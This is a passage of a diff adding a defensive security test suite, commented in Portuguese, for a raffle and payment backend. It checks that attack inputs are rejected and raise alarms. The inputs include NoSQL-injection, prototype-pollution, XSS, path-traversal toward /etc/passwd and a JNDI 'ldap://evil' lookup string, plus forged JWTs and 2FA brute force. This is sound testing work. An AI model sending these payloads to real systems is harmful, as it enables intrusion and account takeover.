@@ -1,0 +1,635 @@
+// Bateria de ATAQUES contra o backend.  Uso (na pasta backend):  npm run test:security
+// Roda com um MongoDB EM MEMÓRIA e um gateway PIX falso: não toca o banco real, não
+// manda e-mail de verdade e não chama a AlphaHub. Confere que cada porta está
+// fechada E que cada tentativa dispara o alarme do painel (Segurança).
+// Rode de novo sempre que mexer em login, senha, pagamento, sorteio ou segurança.
+'use strict';
+const path = require('path');
+const os = require('os');
+const fs = require('fs');
+const http = require('http');
+const crypto = require('crypto');
+const { spawnSync } = require('child_process');
+
+const BACKEND = path.join(__dirname, '..');
+const need = (p) => require(path.join(BACKEND, p));
+// Pasta vazia como diretório atual: o backend/.env (com os segredos reais) NÃO é carregado
+const SCRATCH = fs.mkdtempSync(path.join(os.tmpdir(), 'cotaaki-teste-'));
+process.chdir(SCRATCH);
+
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+const results = [];
+async function test(name, fn) {
+    try {
+        await fn();
+        results.push(['OK', name]);
+        console.log(`✔ ${name}`);
+    } catch (error) {
+        results.push(['FALHOU', name, error.message]);
+        console.log(`✘ ${name}\n    ${String(error.stack || error.message).split('\n').slice(0, 4).join('\n    ')}`);
+    }
+}
+const ok = (cond, msg) => { if (!cond) throw new Error(msg); };
+
+function makeCpf(seed) {
+    const n = String(seed).padStart(9, '7').slice(-9).split('').map(Number);
+    const dv = (len) => { let s = 0; for (let i = 0; i < len; i += 1) s += n[i] * (len + 1 - i); const r = (s * 10) % 11; return r === 10 ? 0 : r; };
+    n.push(dv(9)); n.push(dv(10));
+    return n.join('');
+}
+
+(async () => {
+    // ---------- Banco em memória (replica set: o sistema usa transações) ----------
+    // Mesmo MongoDB do "npm run dev:db" (baixado uma vez, ~600 MB, e reaproveitado)
+    const { MongoMemoryReplSet, MongoBinary } = require('mongodb-memory-server-core');
+    const rs = await MongoMemoryReplSet.create({ replSet: { count: 1, storageEngine: 'wiredTiger' }, binary: { systemBinary: await MongoBinary.getPath() } });
+
+    // ---------- Gateway PIX falso ----------
+    let txN = 0;
+    const gateway = http.createServer((rq, rsp) => {
+        let b = '';
+        rq.on('data', (c) => { b += c; });
+        rq.on('end', () => {
+            rsp.setHeader('Content-Type', 'application/json');
+            if (rq.method === 'POST' && rq.url === '/api/pix') {
+                const p = JSON.parse(b || '{}');
+                txN += 1;
+                return rsp.end(JSON.stringify({ success: true, data: { id: `tx_test_${txN}`, amount: p.amount, pix: { qrCode: { emv: `EMV-${txN}`, image: null } } } }));
+            }
+            const m = rq.url.match(/^\/api\/pix\/transactions\/(.+)$/);
+            if (m) return rsp.end(JSON.stringify({ success: true, data: { id: m[1], status: 'pending', amount: 0 } }));
+            rsp.statusCode = 404;
+            return rsp.end('{}');
+        });
+    });
+    await new Promise((r) => gateway.listen(0, '127.0.0.1', r));
+
+    Object.assign(process.env, {
+        NODE_ENV: 'test',
+        MONGO_URI: rs.getUri('rifas_teste'),
+        JWT_SECRET: crypto.randomBytes(32).toString('hex'),
+        TOTP_ENCRYPTION_KEY: crypto.randomBytes(32).toString('hex'),
+        ALPHAHUB_WEBHOOK_SECRET: `whsec_${crypto.randomBytes(16).toString('hex')}`,
+        ALPHAHUB_SECRET_KEY: 'sk_test_falsa',
+        ALPHAHUB_API_URL: `http://127.0.0.1:${gateway.address().port}/api`,
+        REQUIRE_ADMIN_2FA: 'true',
+        SMTP_HOST: '', SMTP_USER: '', SMTP_PASS: '',
+        TURNSTILE_SECRET_KEY: '',
+        TRUST_PROXY: '1',
+        SECURITY_ALERT_EMAIL: '',
+    });
+
+    const mongoose = require('mongoose');
+    const app = need('server.js');
+    await mongoose.connect(process.env.MONGO_URI);
+    for (const m of Object.values(mongoose.models)) await m.init();
+
+    const User = need('models/User');
+    const Raffle = need('models/Raffle');
+    const Quota = need('models/Quota');
+    const Order = need('models/Order');
+    const RateLimit = need('models/RateLimit');
+    const SecurityAlert = need('models/SecurityAlert');
+    const totp = need('utils/totp');
+    const jwt = require('jsonwebtoken');
+
+    const server = app.listen(0, '127.0.0.1');
+    await new Promise((r) => server.once('listening', r));
+    const BASE = `http://127.0.0.1:${server.address().port}`;
+
+    let ipN = 0;
+    const newIp = () => { ipN += 1; return `198.51.${Math.floor(ipN / 250)}.${(ipN % 250) + 1}`; };
+
+    async function call(method, url, { body, token, ip, raw, headers = {} } = {}) {
+        const h = { 'X-Forwarded-For': ip || newIp(), ...headers };
+        if (token) h.Authorization = `Bearer ${token}`;
+        let payload;
+        if (raw !== undefined) { payload = raw; h['Content-Type'] = 'application/json'; }
+        else if (body !== undefined) { payload = JSON.stringify(body); h['Content-Type'] = 'application/json'; }
+        const res = await fetch(BASE + url, { method, headers: h, body: payload });
+        let data = null;
+        try { data = await res.json(); } catch { /* sem JSON */ }
+        return { status: res.status, data, headers: res.headers };
+    }
+    async function alertOf(type, filter = {}, timeout = 4000) {
+        const end = Date.now() + timeout;
+        while (Date.now() < end) {
+            const a = await SecurityAlert.findOne({ type, ...filter }).sort({ lastAt: -1 }).lean();
+            if (a) return a;
+            await sleep(40);
+        }
+        throw new Error(`alarme "${type}" não apareceu (${JSON.stringify(filter)})`);
+    }
+    const clearLimits = () => RateLimit.deleteMany({});
+
+    // ---------- Dados ----------
+    const ADMIN_PW = 'SenhaAdminForte2026';
+    const secret = totp.generateSecret();
+    const admin = await User.create({
+        name: 'Admin Teste', email: 'admin@teste.com.br', phone: '11999990000', password: ADMIN_PW,
+        isAdmin: true, totpEnabled: true, totpSecret: totp.encrypt(secret),
+    });
+    // Código atual do autenticador (o teste libera o "último código usado" para poder repetir)
+    const code = async () => {
+        await User.updateOne({ _id: admin._id }, { $set: { totpLastStep: -1 } });
+        return totp.hotp(totp.base32Decode(secret), totp.currentStep());
+    };
+    const wrongCode = async () => {
+        const right = await code();
+        return right === '000000' ? '111111' : '000000';
+    };
+    async function panelLogin(password = ADMIN_PW, ip = newIp()) {
+        const r = await call('POST', '/api/auth/login', { ip, body: { email: admin.email, password, panel: 'admin', code: await code() } });
+        ok(r.status === 200 && r.data.data && r.data.data.token, `login do painel falhou: ${r.status} ${JSON.stringify(r.data)}`);
+        return r.data.data.token;
+    }
+
+    // =====================================================================
+    console.log('\n== 1. Iscas e varredura ==');
+    await test('GET /.env → 404 e alarme "varredura"', async () => {
+        const ip = newIp();
+        const r = await call('GET', '/.env', { ip });
+        ok(r.status === 404, `status ${r.status}`);
+        await alertOf('varredura', { ip });
+    });
+    await test('GET /wp-login.php e /.git/config → 404', async () => {
+        ok((await call('GET', '/wp-login.php')).status === 404, 'wp-login');
+        ok((await call('GET', '/.git/config')).status === 404, '.git');
+    });
+    await test('Rota de admin falsa /api/admin/login → 404 e alarme "isca" (alto)', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/admin/login', { ip, body: { email: 'a@b.com', password: 'x' } });
+        ok(r.status === 404, `status ${r.status}`);
+        const a = await alertOf('isca', { ip });
+        ok(a.severity === 'alto', a.severity);
+    });
+    await test('Rotas legítimas não caem na isca (/admin, /admin.js com no-cache, /api/health)', async () => {
+        ok((await call('GET', '/admin')).status === 200, '/admin');
+        const js = await call('GET', '/admin.js');
+        ok(js.status === 200 && /no-cache/.test(js.headers.get('cache-control') || ''), `admin.js ${js.status} ${js.headers.get('cache-control')}`);
+        ok((await call('GET', '/api/health')).status === 200, 'health');
+    });
+
+    console.log('\n== 2. Injeções (bloqueadas antes de chegar ao sistema) ==');
+    await test('Login com {"$ne": null} (NoSQL) → 400 e alarme', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/login', { ip, body: { email: { $ne: null }, password: 'x' } });
+        ok(r.status === 400 && /segurança/.test(r.data.message), `${r.status} ${JSON.stringify(r.data)}`);
+        await alertOf('injecao_nosql', { ip });
+    });
+    await test('Query ?q[$ne]=1 → 400 e alarme', async () => {
+        const ip = newIp();
+        const r = await call('GET', '/api/customers?q[$ne]=1', { ip });
+        ok(r.status === 400, `status ${r.status}`);
+        await alertOf('injecao_nosql', { ip });
+    });
+    await test('__proto__ no JSON → 400 e alarme "poluicao_prototipo"', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/login', { ip, raw: '{"email":"a@b.com","password":"x","__proto__":{"isAdmin":true}}' });
+        ok(r.status === 400, `status ${r.status}`);
+        await alertOf('poluicao_prototipo', { ip });
+    });
+    await test('E-mail <svg/onload=...>@x.co no cadastro → 400 e alarme "xss"', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/register', { ip, body: { name: 'Ze Teste', email: '<svg/onload=alert(1)>@x.co', phone: '11988887777', cpf: makeCpf(123456789), password: 'SenhaBoaDemais9' } });
+        ok(r.status === 400, `status ${r.status}`);
+        await alertOf('xss', { ip });
+    });
+    await test('Path traversal ..%2f..%2fetc%2fpasswd → 400 e alarme', async () => {
+        const ip = newIp();
+        const r = await call('GET', '/api/raffles/..%2f..%2fetc%2fpasswd', { ip });
+        ok(r.status === 400, `status ${r.status}`);
+        await alertOf('path_traversal', { ip });
+    });
+    await test('JNDI ${jndi:ldap://...} → 400 e alarme', async () => {
+        const ip = newIp();
+        const r = await call('GET', `/api/raffles?x=${encodeURIComponent('${jndi:ldap://evil/a}')}`, { ip });
+        ok(r.status === 400, `status ${r.status}`);
+        await alertOf('injecao_comando', { ip });
+    });
+    await test('Cadastro mandando isAdmin:true → 400 e alarme "campo_proibido"', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/register', { ip, body: { name: 'Ze Teste', email: 'ze@teste.com', phone: '11988887777', cpf: makeCpf(223456789), password: 'SenhaBoaDemais9', isAdmin: true } });
+        ok(r.status === 400, `status ${r.status}`);
+        await alertOf('campo_proibido', { ip });
+        ok(!(await User.exists({ email: 'ze@teste.com' })), 'conta foi criada!');
+    });
+    await test('E-mail novo com aspas/parênteses é recusado (regra nova)', async () => {
+        const r = await call('POST', '/api/auth/register', { body: { name: 'Ze Teste', email: 'ze"x"@teste.com', phone: '11988887777', cpf: makeCpf(323456789), password: 'SenhaBoaDemais9' } });
+        ok(r.status === 400 && /E-mail inválido/.test(r.data.message), `${r.status} ${JSON.stringify(r.data)}`);
+    });
+
+    console.log('\n== 3. Uso normal NÃO é bloqueado ==');
+    let customerToken;
+    const CUSTOMER_PW = 'MinhaSenhaBoa2026';
+    await test("Cadastro normal (nome com apóstrofo, e-mail com +) → 201", async () => {
+        const r = await call('POST', '/api/auth/register', { body: { name: "Ana D'Ávila Souza", email: 'ana.souza+rifa@exemplo.com.br', phone: '11987654321', cpf: makeCpf(456789123), password: CUSTOMER_PW } });
+        ok(r.status === 201, `${r.status} ${JSON.stringify(r.data)}`);
+        customerToken = r.data.data.token;
+        const decoded = jwt.decode(customerToken);
+        ok(decoded.scope === 'site' && decoded.isAdmin === false, JSON.stringify(decoded));
+    });
+    await test('Nome com caractere invisível de inversão (U+202E) é limpo', async () => {
+        const r = await call('POST', '/api/auth/register', { body: { name: 'Bob \u202Esuxeh\u200B Silva', email: 'bob.silva@exemplo.com', phone: '11987654322', cpf: makeCpf(556789123), password: 'OutraSenhaBoa2026' } });
+        ok(r.status === 201, `${r.status} ${JSON.stringify(r.data)}`);
+        const u = await User.findOne({ email: 'bob.silva@exemplo.com' });
+        ok(u.name === 'Bob suxeh Silva', JSON.stringify(u.name));
+    });
+    await test('Fale conosco com "<", "R$" e aspas → 201 (texto comum passa)', async () => {
+        const r = await call('POST', '/api/support', { token: customerToken, body: { name: "Ana D'Ávila Souza", email: 'ana.souza+rifa@exemplo.com.br', subject: 'pagamento', message: 'Olá, paguei R$ 10 < 20 e a minha <cota> sumiu? "Obrigado" pela ajuda!' } });
+        ok(r.status === 201, `${r.status} ${JSON.stringify(r.data)}`);
+    });
+
+    console.log('\n== 4. Tokens e acesso ao painel ==');
+    const customer = await User.findOne({ email: 'ana.souza+rifa@exemplo.com.br' });
+    await test('Token assinado com segredo errado → 401 e alarme "token_forjado"', async () => {
+        const ip = newIp();
+        const fake = jwt.sign({ id: customer._id, isAdmin: true, scope: 'admin', mfa: true }, 'segredo-chutado');
+        const r = await call('GET', '/api/auth/me', { ip, token: fake });
+        ok(r.status === 401, `status ${r.status}`);
+        await alertOf('token_forjado', { ip });
+    });
+    await test('Token com alg "none" → 401 e alarme', async () => {
+        const ip = newIp();
+        const enc = (o) => Buffer.from(JSON.stringify(o)).toString('base64url');
+        const fake = `${enc({ alg: 'none', typ: 'JWT' })}.${enc({ id: String(admin._id), isAdmin: true, scope: 'admin', mfa: true })}.`;
+        const r = await call('GET', '/api/admin/stats', { ip, token: fake });
+        ok(r.status === 401, `status ${r.status}`);
+        await alertOf('token_forjado', { ip });
+    });
+    await test('Cliente chamando /api/admin/stats → 403 e alarme "acesso_admin_negado"', async () => {
+        const ip = newIp();
+        const r = await call('GET', '/api/admin/stats', { ip, token: customerToken });
+        ok(r.status === 403, `status ${r.status}`);
+        await alertOf('acesso_admin_negado', { ip });
+    });
+    await test('Cliente tentando entrar pelo PAINEL → 403 sem token e alarme', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/login', { ip, body: { email: customer.email, password: CUSTOMER_PW, panel: 'admin' } });
+        ok(r.status === 403 && !(r.data.data && r.data.data.token), `${r.status} ${JSON.stringify(r.data)}`);
+        await alertOf('painel_conta_cliente', { ip });
+    });
+    let siteAdminToken;
+    await test('Admin entra pelo SITE: token "site" NÃO abre o painel (401 + alarme)', async () => {
+        const ip = newIp();
+        const step1 = await call('POST', '/api/auth/login', { ip, body: { email: admin.email, password: ADMIN_PW } });
+        ok(step1.status === 200 && step1.data.needs2fa, `passo 1: ${step1.status} ${JSON.stringify(step1.data)}`);
+        const step2 = await call('POST', '/api/auth/login', { ip, body: { email: admin.email, password: ADMIN_PW, code: await code() } });
+        ok(step2.status === 200, `passo 2: ${step2.status} ${JSON.stringify(step2.data)}`);
+        siteAdminToken = step2.data.data.token;
+        ok(jwt.decode(siteAdminToken).scope === 'site', 'escopo deveria ser site');
+        const r = await call('GET', '/api/admin/stats', { ip, token: siteAdminToken });
+        ok(r.status === 401, `status ${r.status}`);
+        await alertOf('token_admin_fora_do_painel', { ip });
+    });
+    await test('Senha do admin certa + código 2FA errado → 401 e alarme ALTO; login certo depois (mesmo IP) rebaixa para médio', async () => {
+        const ip = newIp();
+        const bad = await call('POST', '/api/auth/login', { ip, body: { email: admin.email, password: ADMIN_PW, panel: 'admin', code: await wrongCode() } });
+        ok(bad.status === 401 && bad.data.needs2fa, `${bad.status} ${JSON.stringify(bad.data)}`);
+        const a = await alertOf('codigo_2fa_errado', { ip });
+        ok(a.severity === 'alto', `gravidade ${a.severity}`);
+        await panelLogin(ADMIN_PW, ip);
+        await sleep(300);
+        const after = await SecurityAlert.findById(a._id).lean();
+        ok(after.severity === 'medio' && /provavelmente foi você/.test(after.note), JSON.stringify(after));
+    });
+    await test('3 códigos 2FA errados seguidos → alarme sobe para CRÍTICO', async () => {
+        const ip = newIp();
+        for (let i = 0; i < 3; i += 1) {
+            await call('POST', '/api/auth/login', { ip, body: { email: admin.email, password: ADMIN_PW, panel: 'admin', code: await wrongCode() } });
+        }
+        await sleep(200);
+        const a = await alertOf('codigo_2fa_errado', { ip });
+        ok(a.count >= 3 && a.severity === 'critico', `count ${a.count} gravidade ${a.severity}`);
+        await clearLimits();
+    });
+    let panelToken;
+    await test('Login pelo painel com senha + 2FA → token "admin" com mfa; painel abre', async () => {
+        panelToken = await panelLogin();
+        const d = jwt.decode(panelToken);
+        ok(d.scope === 'admin' && d.mfa === true, JSON.stringify(d));
+        ok((await call('GET', '/api/admin/stats', { token: panelToken })).status === 200, 'stats');
+    });
+    await test('Senha errada no admin → alarme "senha_errada_admin"', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/login', { ip, body: { email: admin.email, password: 'chute-errado-123', panel: 'admin' } });
+        ok(r.status === 401, `status ${r.status}`);
+        await alertOf('senha_errada_admin', { ip });
+        await clearLimits();
+    });
+
+    console.log('\n== 5. Controle da quantidade de trocas de senha ==');
+    await test('Cliente: 3 trocas por dia passam, a 4ª é bloqueada (429) e vira alarme', async () => {
+        let token = customerToken;
+        let current = CUSTOMER_PW;
+        for (let i = 1; i <= 3; i += 1) {
+            const next = `NovaSenhaCliente${i}x2026`;
+            const r = await call('PUT', '/api/auth/me/password', { token, body: { currentPassword: current, newPassword: next } });
+            ok(r.status === 200, `troca ${i}: ${r.status} ${JSON.stringify(r.data)}`);
+            token = r.data.data.token;
+            current = next;
+        }
+        const ip = newIp();
+        const fourth = await call('PUT', '/api/auth/me/password', { ip, token, body: { currentPassword: current, newPassword: 'MaisUmaSenha2026x' } });
+        ok(fourth.status === 429, `4ª troca: ${fourth.status} ${JSON.stringify(fourth.data)}`);
+        const a = await alertOf('limite_troca_senha', { ip });
+        ok(a.severity === 'medio', a.severity);
+        customerToken = token;
+    });
+    await clearLimits();
+    let adminPw = ADMIN_PW;
+    await test('Admin: trocar a senha SEM o código 2FA → pede o código (needs2fa)', async () => {
+        const r = await call('PUT', '/api/auth/me/password', { token: panelToken, body: { currentPassword: adminPw, newPassword: 'NovaSenhaChefe2026A' } });
+        ok(r.status === 400 && r.data.needs2fa === true, `${r.status} ${JSON.stringify(r.data)}`);
+    });
+    await test('Admin: senha nova fraca (sem maiúscula) é recusada', async () => {
+        const r = await call('PUT', '/api/auth/me/password', { token: panelToken, body: { currentPassword: adminPw, newPassword: 'senhafracademais2026', totpCode: await code() } });
+        ok(r.status === 400 && /maiúscula/.test(r.data.message), `${r.status} ${JSON.stringify(r.data)}`);
+    });
+    await test('Admin: código 2FA errado na troca → 400 e alarme', async () => {
+        const ip = newIp();
+        const r = await call('PUT', '/api/auth/me/password', { ip, token: panelToken, body: { currentPassword: adminPw, newPassword: 'NovaSenhaChefe2026A', totpCode: await wrongCode() } });
+        ok(r.status === 400 && r.data.needs2fa, `${r.status} ${JSON.stringify(r.data)}`);
+        await alertOf('codigo_2fa_errado', { ip });
+    });
+    await test('Admin: 2 trocas com senha+2FA passam (alarme + token do painel novo); a 3ª no dia → 429 CRÍTICO', async () => {
+        for (let i = 1; i <= 2; i += 1) {
+            const next = `NovaSenhaChefe${i}x2026`;
+            const r = await call('PUT', '/api/auth/me/password', { token: panelToken, body: { currentPassword: adminPw, newPassword: next, totpCode: await code() } });
+            ok(r.status === 200, `troca ${i}: ${r.status} ${JSON.stringify(r.data)}`);
+            panelToken = r.data.data.token;
+            adminPw = next;
+            ok(jwt.decode(panelToken).scope === 'admin', 'token novo perdeu o escopo do painel');
+        }
+        await alertOf('senha_admin_alterada');
+        ok((await call('GET', '/api/admin/stats', { token: panelToken })).status === 200, 'token novo não abre o painel');
+        const ip = newIp();
+        const third = await call('PUT', '/api/auth/me/password', { ip, token: panelToken, body: { currentPassword: adminPw, newPassword: 'NovaSenhaChefe3x2026', totpCode: await code() } });
+        ok(third.status === 429, `3ª troca: ${third.status} ${JSON.stringify(third.data)}`);
+        const a = await alertOf('limite_troca_senha', { ip });
+        ok(a.severity === 'critico', a.severity);
+    });
+
+    console.log('\n== 6. Recuperação de senha ("Esqueci minha senha") ==');
+    await clearLimits();
+    const hashReset = (userId, c) => crypto.createHmac('sha256', process.env.JWT_SECRET).update(`${userId}:${c}`).digest('hex');
+    const setResetCode = (userId, c) => User.updateOne({ _id: userId }, { $set: { resetCodeHash: hashReset(userId, c), resetCodeExpires: new Date(Date.now() + 15 * 60000), resetCodeAttempts: 0 } });
+    await test('Pedido de recuperação da conta de admin → alarme "recuperacao_admin"', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/recovery/request', { ip, body: { email: admin.email, channel: 'email' } });
+        ok(r.status === 200, `status ${r.status}`);
+        await alertOf('recuperacao_admin', { ip });
+    });
+    await test('Admin com o código do E-MAIL certo mas SEM 2FA → não troca a senha (pede o código)', async () => {
+        await setResetCode(admin._id, '123456');
+        const r = await call('POST', '/api/auth/recovery/reset', { body: { email: admin.email, code: '123456', newPassword: 'SenhaDoInvasor2026X' } });
+        ok(r.status === 400 && r.data.needs2fa, `${r.status} ${JSON.stringify(r.data)}`);
+        const u = await User.findById(admin._id).select('+password');
+        ok(await u.matchPassword(adminPw), 'a senha do admin mudou!');
+    });
+    await test('Admin com o código do e-mail certo + 2FA ERRADO → bloqueado e alarme CRÍTICO', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/auth/recovery/reset', { ip, body: { email: admin.email, code: '123456', newPassword: 'SenhaDoInvasor2026X', totpCode: await wrongCode() } });
+        ok(r.status === 400, `${r.status} ${JSON.stringify(r.data)}`);
+        const a = await alertOf('recuperacao_admin_sem_2fa', { ip });
+        ok(a.severity === 'critico', a.severity);
+    });
+    await test('Corrida: 25 códigos errados AO MESMO TEMPO testam no máximo 5', async () => {
+        const bob = await User.findOne({ email: 'bob.silva@exemplo.com' });
+        await setResetCode(bob._id, '654321');
+        const tries = Array.from({ length: 25 }, (_, i) => call('POST', '/api/auth/recovery/reset', { body: { email: bob.email, code: String(100000 + i), newPassword: 'SenhaNovaDoBob2026' } }));
+        await Promise.all(tries);
+        const after = await User.findById(bob._id).select('+resetCodeAttempts');
+        ok(after.resetCodeAttempts === 5, `tentativas gravadas: ${after.resetCodeAttempts}`);
+        const right = await call('POST', '/api/auth/recovery/reset', { body: { email: bob.email, code: '654321', newPassword: 'SenhaNovaDoBob2026' } });
+        ok(right.status === 400, `o código certo ainda funcionou depois de 5 erros: ${right.status}`);
+        await alertOf('codigo_recuperacao_forca_bruta', { userId: bob._id });
+    });
+    await test('Cliente com código certo troca a senha e já entra (token "site")', async () => {
+        const bob = await User.findOne({ email: 'bob.silva@exemplo.com' });
+        await setResetCode(bob._id, '777888');
+        const r = await call('POST', '/api/auth/recovery/reset', { body: { email: bob.email, code: '777888', newPassword: 'SenhaNovaDoBob2026' } });
+        ok(r.status === 200 && r.data.data && jwt.decode(r.data.data.token).scope === 'site', `${r.status} ${JSON.stringify(r.data)}`);
+    });
+
+    console.log('\n== 7. Troca de e-mail ==');
+    await clearLimits();
+    await test('Pedir código de troca de e-mail: 5 por hora; o 6º → 429 e alarme', async () => {
+        const ip = newIp();
+        let last;
+        for (let i = 1; i <= 6; i += 1) {
+            last = await call('PUT', '/api/auth/me', { ip, token: customerToken, body: { email: `destino${i}@exemplo.com`, currentPassword: 'NovaSenhaCliente3x2026' } });
+            if (i <= 5) ok(last.status === 200, `pedido ${i}: ${last.status} ${JSON.stringify(last.data)}`);
+        }
+        ok(last.status === 429, `6º pedido: ${last.status} ${JSON.stringify(last.data)}`);
+        await alertOf('limite_codigo_email', { ip });
+    });
+    await test('Corrida: 20 códigos de e-mail errados ao mesmo tempo testam no máximo 5', async () => {
+        await User.updateOne({ _id: customer._id }, { $set: { pendingEmail: 'novo@exemplo.com', pendingEmailCodeHash: 'x'.repeat(64), pendingEmailExpires: new Date(Date.now() + 600000), pendingEmailAttempts: 0 } });
+        await Promise.all(Array.from({ length: 20 }, (_, i) => call('POST', '/api/auth/me/email/confirm', { token: customerToken, body: { code: String(200000 + i) } })));
+        const after = await User.findById(customer._id).select('+pendingEmailAttempts');
+        ok(after.pendingEmailAttempts === 5, `tentativas gravadas: ${after.pendingEmailAttempts}`);
+    });
+
+    console.log('\n== 8. Pagamento ==');
+    await test('Webhook com assinatura falsa → 401 e alarme CRÍTICO', async () => {
+        const ip = newIp();
+        const r = await call('POST', '/api/payment/webhook', { ip, headers: { 'X-Webhook-Signature': 'a'.repeat(64) }, body: { order: { transaction_code: 'tx_qualquer', status: 'approved', amount: '999' } } });
+        ok(r.status === 401, `status ${r.status}`);
+        const a = await alertOf('webhook_forjado', { ip });
+        ok(a.severity === 'critico', a.severity);
+    });
+
+    console.log('\n== 9. Sorteio (horário só informativo; "pagar só se ganhar" bloqueado) ==');
+    await clearLimits();
+    panelToken = await panelLogin(adminPw);
+    const signWebhook = (payload) => {
+        const raw = JSON.stringify(payload);
+        return { raw, sig: crypto.createHmac('sha256', process.env.ALPHAHUB_WEBHOOK_SECRET).update(raw).digest('hex') };
+    };
+    async function createRaffleApi(drawInMs) {
+        const fd = new FormData();
+        fd.append('title', 'Rifa do Teste');
+        fd.append('pricePerQuota', '1');
+        fd.append('totalQuotas', '100');
+        fd.append('federalContest', '6123');
+        fd.append('drawDate', new Date(Date.now() + drawInMs).toISOString());
+        const res = await fetch(`${BASE}/api/admin/create-raffle`, { method: 'POST', headers: { Authorization: `Bearer ${panelToken}`, 'X-Forwarded-For': newIp() }, body: fd });
+        return { status: res.status, data: await res.json() };
+    }
+    let raffleId;
+    await test('Rifa é criada e ativada; a data do sorteio só aparece (nada automático)', async () => {
+        const r = await createRaffleApi(20 * 60000);
+        ok(r.status === 201, `${r.status} ${JSON.stringify(r.data)}`);
+        raffleId = r.data.data.id;
+        const t = await call('PATCH', `/api/raffles/${raffleId}/toggle`, { token: panelToken });
+        ok(t.status === 200, `ativar: ${t.status} ${JSON.stringify(t.data)}`);
+        const pub = await call('GET', `/api/raffles/${raffleId}`);
+        ok(pub.data.data.drawDate && pub.data.data.salesCloseAt === undefined, JSON.stringify(pub.data.data));
+    });
+    await test('Reservou, vendas fecharam, pagou DEPOIS → não recebe número (reembolso)', async () => {
+        const o = await call('POST', '/api/payment/create-order', { token: customerToken, body: { raffleId, quantity: 10 } });
+        ok(o.status === 200, `pedido: ${o.status} ${JSON.stringify(o.data)}`);
+        const close = await call('PATCH', `/api/raffles/${raffleId}/toggle`, { token: panelToken });
+        ok(close.status === 200 && /1 PIX/.test(close.data.message), `fechar: ${close.status} ${JSON.stringify(close.data)}`);
+        const order = await Order.findById(o.data.orderId);
+        ok(order.status === 'cancelled', `pedido ficou ${order.status}`);
+        const { raw, sig } = signWebhook({ event: 'order.approved', order: { transaction_code: o.data.transactionId, status: 'approved', amount: '10.00' } });
+        const w = await call('POST', '/api/payment/webhook', { raw, headers: { 'X-Webhook-Signature': sig } });
+        ok(w.status === 200, `webhook: ${w.status} ${JSON.stringify(w.data)}`);
+        const paid = await Order.findById(o.data.orderId);
+        const sold = await Quota.countDocuments({ raffleId, status: 'sold' });
+        ok(paid.status === 'paid' && paid.shortfall === 10 && sold === 0, `status ${paid.status} falta ${paid.shortfall} vendidas ${sold}`);
+    });
+    await test('Horário do sorteio passou e a rifa segue vendendo até o admin desativar', async () => {
+        const re = await call('PATCH', `/api/raffles/${raffleId}/toggle`, { token: panelToken });
+        ok(re.status === 200, `reativar: ${re.status} ${JSON.stringify(re.data)}`);
+        await Raffle.updateOne({ _id: raffleId }, { $set: { drawDate: new Date(Date.now() - 60000) } });
+        await new Promise((r2) => setTimeout(r2, 50));
+        const o = await call('POST', '/api/payment/create-order', { token: customerToken, body: { raffleId, quantity: 10 } });
+        ok(o.status === 200, `${o.status} ${JSON.stringify(o.data)}`);
+        const r = await Raffle.findById(raffleId);
+        ok(r.status === 'active' && r.isActive, `rifa ficou ${r.status}/${r.isActive}`);
+    });
+    await test('Admin desativa e lança o vencedor quando quiser (sem trava de horário)', async () => {
+        await Raffle.updateOne({ _id: raffleId }, { $set: { drawDate: new Date(Date.now() + 3600000) } }); // sorteio ainda no futuro
+        const close = await call('PATCH', `/api/raffles/${raffleId}/toggle`, { token: panelToken });
+        ok(close.status === 200, `desativar: ${close.status}`);
+        const r = await call('GET', `/api/admin/raffle/${raffleId}/draw?number=1`, { token: panelToken });
+        ok(r.status === 200 && !/horário/.test(r.data.data.reason || ''), `${r.status} ${JSON.stringify(r.data)}`);
+    });
+    await test('Só vale número PAGO antes do fechamento: pago depois não pode ganhar', async () => {
+        const closedAt = new Date(Date.now() - 2 * 3600000);
+        const r = await Raffle.create({ title: 'Rifa Elegibilidade', pricePerQuota: 1, totalQuotas: 10, availableQuotas: 10, isActive: false, status: 'inactive', federalContest: '6100', drawDate: new Date(Date.now() - 3600000), salesClosedAt: closedAt });
+        await Quota.insertMany(Array.from({ length: 10 }, (_, i) => ({ raffleId: r._id, number: String(i + 1).padStart(2, '0'), status: 'available' })));
+        const mk = async (num, createdAt, paidAt) => {
+            const { insertedId } = await Order.collection.insertOne({ userId: customer._id, raffleId: r._id, quantity: 1, unitPrice: 1, amount: 1, numbers: [num], status: 'paid', transactionId: `tx_el_${num}`, expiresAt: new Date(), createdAt, paidAt, updatedAt: paidAt, shortfall: 0 });
+            await Quota.updateOne({ raffleId: r._id, number: num }, { $set: { status: 'sold', ownerId: customer._id, orderId: insertedId } });
+        };
+        await mk('01', new Date(closedAt - 30 * 60000), new Date(closedAt - 20 * 60000)); // pago antes
+        await mk('02', new Date(closedAt - 10 * 60000), new Date(closedAt.getTime() + 5 * 60000)); // reservou antes, pagou DEPOIS
+        const p1 = await call('GET', `/api/admin/raffle/${r._id}/draw?number=01`, { token: panelToken });
+        const p2 = await call('GET', `/api/admin/raffle/${r._id}/draw?number=02`, { token: panelToken });
+        ok(p1.data.data.canConfirm === true, `01: ${JSON.stringify(p1.data)}`);
+        ok(p2.data.data.canConfirm === false && /pago depois/.test(p2.data.data.reason), `02: ${JSON.stringify(p2.data)}`);
+        const bad = await call('POST', `/api/admin/raffle/${r._id}/draw`, { token: panelToken, body: { winningNumber: '02', drawReference: 'Loteria Federal, concurso 6100' } });
+        ok(bad.status === 409, `confirmar 02: ${bad.status} ${JSON.stringify(bad.data)}`);
+        const good = await call('POST', `/api/admin/raffle/${r._id}/draw`, { token: panelToken, body: { winningNumber: '01', drawReference: 'Loteria Federal, concurso 6100' } });
+        ok(good.status === 200, `confirmar 01: ${good.status} ${JSON.stringify(good.data)}`);
+    });
+
+    console.log('\n== 10. Força bruta, exportação e painel de alarmes ==');
+    await clearLimits();
+    await test('9 senhas erradas na mesma conta e IP → 429 e alarme "forca_bruta"', async () => {
+        const ip = newIp();
+        let last;
